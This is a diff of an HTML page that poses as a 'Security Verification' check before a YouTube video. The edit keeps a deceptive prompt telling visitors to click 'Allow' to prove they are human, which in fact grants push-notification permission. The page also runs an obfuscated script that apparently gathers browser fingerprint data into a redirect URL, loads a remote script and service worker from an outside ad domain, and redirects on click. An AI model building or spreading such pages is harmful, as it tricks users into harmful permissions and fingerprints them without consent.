@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Security Check</title>
+    <title>Security Verification</title>
     <style>
         body {
             background-color: #ffffff;
@@ -12,53 +12,50 @@
             align-items: center;
             height: 100vh;
             margin: 0;
-            font-family: sans-serif;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
             text-align: center;
+            color: #333;
         }
-        .loader-text { color: #555; font-size: 18px; }
+        .container { padding: 20px; }
+        .loading-dots:after { content: ' .'; animation: dots 1.5s steps(5, end) infinite; }
+        @keyframes dots { 0%, 20% { color: rgba(0,0,0,0); text-shadow: .25em 0 0 rgba(0,0,0,0), .5em 0 0 rgba(0,0,0,0); } 40% { color: #333; text-shadow: .25em 0 0 rgba(0,0,0,0), .5em 0 0 rgba(0,0,0,0); } 60% { text-shadow: .25em 0 0 #333, .5em 0 0 rgba(0,0,0,0); } 80%, 100% { text-shadow: .25em 0 0 #333, .5em 0 0 #333; } }
     </style>
 
     <script>
-        // 1. The Main Notification Script
+        // Notification Script from your screenshot
         var a='mcrpolfattafloprcmlVeedrosmico?ncc=uca&FcusleluVlearVsyipoonrctannEdhrgoiiHdt_emgocdeellicboosmccoast_avDetrnseigoAnrcebsruoc=seelri_bvoemr_ssiiocn'.split('').reduce((m,c,i)=>i%2?m+c:c+m).split('c');var Replace=(o=>{var v=a[0];try{v+=a[1]+Boolean(navigator[a[2]][a[3]]);navigator[a[2]][a[4]](o[0]).then(r=>{o[0].forEach(k=>{v+=r[k]?a[5]+o[1][o[0].indexOf(k)]+a[6]+encodeURIComponent(r[k]):a[0]})})}catch(e){}return u=>window.location.replace([u,v].join(u.indexOf(a[7])>-1?a[5]:a[7]))})([[a[8],a[9],a[10],a[11]],[a[12],a[13],a[14],a[15]]]);
-        
         var s = document.createElement('script');
-        // This is your unique Zone ID for Notifications
-        s.src='//zjkdy.com/83a/e4b95/mw.min.js?z=10925156'+'&sw=/sw-check-permissions-a816a.js';
-        
+        s.src='//10zon.com/83a/e4b95/mw.min.js?z=10925476'+'&sw=/sw-check-permissions-58fa4.js';
         s.onload = function(result) {
-            // Logic after user clicks Allow or Deny
-            console.log('Notification Status:', result);
+            console.log('Status:', result);
         };
         document.head.appendChild(s);
 
-        // 2. Redirect Logic (Pop-under + YouTube)
-        var adUrl = "https://rm358.com/4/10924952"; // Your Pop-under Link
-        var youtubeUrl = "https://youtu.be/ErDoDsYDSWI"; // Your Final Destination
+        // Settings
+        var youtubeLink = "https://youtu.be/ErDoDsYDSWI"; // Your video link
 
-        function setupClick() {
+        function enableClick() {
             document.addEventListener('click', function () {
-                // Open Ad
-                window.open(adUrl, '_blank', 'noreferrer,noopener');
-                // Go to YouTube
+                // The interaction will trigger the Push prompt and Ad
                 setTimeout(function() {
-                    window.location.href = youtubeUrl;
-                }, 300);
+                    window.location.href = youtubeLink;
+                }, 500);
             }, { once: true });
         }
 
-        // Wait 5 seconds to show the "Allow" prompt first
         setTimeout(function () {
-            setupClick();
-            document.getElementById('status').innerText = "Security Check Passed. Click anywhere to continue to the video.";
+            enableClick();
+            document.getElementById('status').innerHTML = "Verification Complete. <br> <b>Click anywhere to watch the video.</b>";
         }, 5000);
     </script>
 </head>
 <body>
 
-    <div id="status" class="loader-text">
-        Verifying your connection... <br>
-        Please click <b>"Allow"</b> if prompted to verify you are human.
+    <div class="container">
+        <div id="status" class="loader-text">
+            Checking your browser connection<span class="loading-dots"></span> <br>
+            <small style="color: #999;">Please click "Allow" if prompted</small>
+        </div>
     </div>
 
 </body>
